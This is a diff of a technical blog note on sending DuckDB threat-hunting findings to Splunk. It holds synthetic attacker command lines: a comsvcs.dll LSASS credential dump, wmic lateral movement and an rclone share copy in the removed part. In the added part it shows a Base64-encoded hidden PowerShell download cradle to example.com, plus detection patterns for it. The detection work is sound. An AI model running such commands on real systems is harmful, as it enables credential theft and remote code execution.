@@ -42,68 +42,81 @@ The token lives in a DuckDB secret, matched by the URL. It is never part of
 the query, so it does not end up in the shell history, in a query log or in
 a screenshot of the terminal. `duckdb_secrets()` shows it as `redacted`.
 
-## A small investigation, end to end
+## A Windows example: an encoded PowerShell command, from Sysmon to Splunk
 
-Four findings from a synthetic intrusion: a credential dump through
-`comsvcs.dll`, lateral movement with WMI, the command that arrived on the
-file server, and an `rclone` copy of a share.
-
-```sql
-CREATE TABLE findings AS
-SELECT * FROM (VALUES
-  (TIMESTAMP '2026-12-05 10:02:11', 'WS-014', 'H1 credential access', 'rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 712 C:\Temp\d.bin full', 'T1003.001'),
-  (TIMESTAMP '2026-12-05 10:04:37', 'WS-014', 'H2 lateral movement', 'wmic /node:SRV-FS01 process call create "cmd /c whoami"', 'T1047'),
-  (TIMESTAMP '2026-12-05 10:09:58', 'SRV-FS01', 'H2 lateral movement', 'cmd.exe /c whoami', 'T1047'),
-  (TIMESTAMP '2026-12-05 10:15:20', 'SRV-FS01', 'H3 exfiltration', 'rclone.exe copy D:\Shares\Finance remote:backup', 'T1567.002')
-) AS t(ts, host, hypothesis, command_line, technique);
-```
-
-Before sending anything, I want to see what Splunk will receive. Any target
-that is not a URL gets the same events written to a file, one per line:
-
-```sql
-COPY findings TO 'findings_hec.json'
-    (FORMAT splunk_hec, INDEX 'threat_hunting', SOURCETYPE 'duckdb:hunting', HOST_COLUMN 'host');
-```
-
-The first line of that file:
+The case: a user opens an invoice attachment, Word starts PowerShell with a
+Base64-encoded command, and the command downloads and runs a script. Sysmon
+records it as a process-creation event (ID 1). The evidence arrives as
+Sysmon events exported to JSON, one per line, the way tools such as
+`evtx_dump` or `Get-WinEvent | ConvertTo-Json` write them:
 
 ```json
-{"time":1796464931.000000,"host":"WS-014","source":"duckdb","sourcetype":"duckdb:hunting","index":"threat_hunting","event":{"ts":"2026-12-05 10:02:11","hypothesis":"H1 credential access","command_line":"rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 712 C:\\Temp\\d.bin full","technique":"T1003.001"}}
+{"EventID": 1, "UtcTime": "2026-12-05 10:00:44.871", "Computer": "WS-014.corp.example", "User": "CORP\\ana.souza", "ProcessId": 7512, "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZQB4AGEAbQBwAGwAZQAuAGMAbwBtAC8AdQBwAGQAYQB0AGUALgBwAHMAMQAnACkA", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", ...}
 ```
 
-The file also covers networks where the analysis machine cannot reach
-Splunk: it can be carried elsewhere and sent with
-`curl --data-binary @findings_hec.json`.
+The sample has seven events from four machines
+([sysmon_eid1.json](samples/duckdb-splunk-hec/sysmon_eid1.json), and the
+hunt in [hunt.sql](samples/duckdb-splunk-hec/hunt.sql)). Two of them run
+PowerShell with an encoded command. One is the attack. The other is a
+management agent on `SRV-MGMT01` that encodes a harmless
+`Get-CimInstance` query, which is common in real fleets and the reason
+"PowerShell with `-enc`" alone is a noisy rule. The hunt has to decode the
+command and look at what it does.
 
-Then the real send, with an investigation id so the events can be found as a
-group:
+PowerShell encodes the command as UTF-16LE before Base64. DuckDB has no
+UTF-16 decoder, but for ASCII text every second byte is a zero, so dropping
+the zeros after `from_base64` gives the text back:
 
 ```sql
-COPY (SELECT *, 'INC-2026-002' AS investigation FROM findings)
-  TO 'https://splunk.example.com:8088'
-  (FORMAT splunk_hec, INDEX 'threat_hunting', SOURCETYPE 'duckdb:hunting', HOST_COLUMN 'host');
+-- 1. read the Sysmon process-creation events exported as JSON
+CREATE TABLE eid1 AS FROM read_json('sysmon_eid1.json');
+
+-- 2. PowerShell launched with an encoded command: decode the UTF-16LE Base64
+CREATE TABLE findings AS
+SELECT UtcTime AS ts,
+       split_part(Computer, '.', 1) AS host,
+       "User" AS user_name,
+       parse_filename(ParentImage) AS parent,
+       replace(decode(from_base64(regexp_extract(CommandLine, '-(?:e|enc|encodedcommand)\s+([A-Za-z0-9+/=]+)', 1, 'i'))), chr(0), '') AS decoded,
+       CommandLine AS command_line,
+       'INC-2026-011' AS investigation
+FROM eid1
+WHERE EventID = 1
+  AND Image ILIKE '%\powershell.exe'
+  AND regexp_matches(CommandLine, '\s-(e|enc|encodedcommand)\s', 'i')
+  AND (decoded ILIKE '%downloadstring%' OR decoded ILIKE '%iex%' OR parent IN ('WINWORD.EXE', 'EXCEL.EXE'));
 ```
 
-And on the Splunk side, from the search API of the test instance:
+Of the seven events, one is left: PowerShell started by `WINWORD.EXE` on
+`WS-014`, whose command decodes to a download cradle. The management agent's
+command decodes to a WMI query and drops out. Then one `COPY` sends the
+finding to Splunk.
 
-```
-index=threat_hunting sourcetype="duckdb:hunting" investigation="INC-2026-002"
-| sort _time | eval time=strftime(_time, "%Y-%m-%d %H:%M:%S")
-| table time host hypothesis technique
-```
+The whole session, in a terminal. The token lives in a persistent secret
+created earlier, so the session shows it only as `redacted`:
 
-```
-time,host,hypothesis,technique
-"2026-12-05 10:02:11","WS-014","H1 credential access","T1003.001"
-"2026-12-05 10:04:37","WS-014","H2 lateral movement",T1047
-"2026-12-05 10:09:58","SRV-FS01","H2 lateral movement",T1047
-"2026-12-05 10:15:20","SRV-FS01","H3 exfiltration","T1567.002"
-```
+![DuckDB session: the secrets with the token redacted, the hunt over the Sysmon events, the decoded PowerShell command, and the COPY that sends the finding to Splunk](images/duckdb-splunk-hec-terminal.png)
 
-`_time` is the time of the finding, not the time it was sent, so the events
-fall in the right place on the timeline next to the original telemetry. The
-fields are extracted at search time because the event is JSON.
+And the finding in Splunk, a few seconds later:
+
+![Splunk search for the investigation: one event from host WS-014, sourcetype sysmon:hunt, with the encoded command line, the decoded download cradle, the parent WINWORD.EXE and the user extracted as fields](images/duckdb-splunk-hec-splunk.png)
+
+A few details in that screen are the extension at work:
+
+- `_time` is `10:00:44.871` on 5 December, the moment PowerShell started,
+  taken from the `ts` column. The finding sits on the timeline next to the
+  original telemetry, not at the time it was sent.
+- `host` is `WS-014`, from `HOST_COLUMN 'host'`, so the finding can be joined
+  with everything else Splunk has for that machine.
+- `command_line`, `decoded`, `parent` and `user_name` are already fields,
+  because the event is JSON. The Base64 and the decoded text travel together,
+  so whoever opens the event sees both the evidence and what it means.
+- `investigation` groups the event with the rest of the case.
+
+Before sending anything, the same `COPY` can point at a file instead of a
+URL. Splunk receives exactly what is written there, one event per line, and
+the file can be carried to a network where Splunk is reachable and sent with
+`curl --data-binary @file.json`.
 
 ## Four things a real Splunk taught me
 
@@ -113,8 +126,8 @@ below showed up only when the extension talked to a real Splunk (a Splunk
 
 **1. A column name can collide with Splunk's own fields.** My first version
 put the whole row inside `event`, including the `host` column that was also
-used as the event host. Splunk extracted `host` again from the JSON, and the
-search above came back with `WS-014` twice in every row: a multivalued host.
+used as the event host. Splunk extracted `host` again from the JSON, and every
+search came back with `WS-014` twice in each row: a multivalued host.
 The column named in `HOST_COLUMN` is now used only for the event host and
 left out of the body. Nothing is lost, because its value is the host.
 
@@ -216,5 +229,7 @@ INSTALL splunk_hec FROM community;
 - **The talk: Threat Hunting com DuckDB**: [https://github.com/debugactiveprocess/threat-hunting-duckdb](https://github.com/debugactiveprocess/threat-hunting-duckdb)
 - **Previous note: Using DuckDB for CTI and DFIR Investigations**: [Using-DuckDB-for-CTI-and-DFIR-Investigations.md](Using-DuckDB-for-CTI-and-DFIR-Investigations.md)
 
-*(The findings in this note are synthetic, made for the example. The Splunk
-output comes from a local Splunk 10.6 test instance.)*
+*(The Sysmon events, machines and users in this note are synthetic, made for
+the example; the address in the PowerShell command is the reserved
+`example.com`. The terminal and Splunk screenshots are real, from a DuckDB
+2.0.1 build and a local Splunk 10.6 test instance.)*
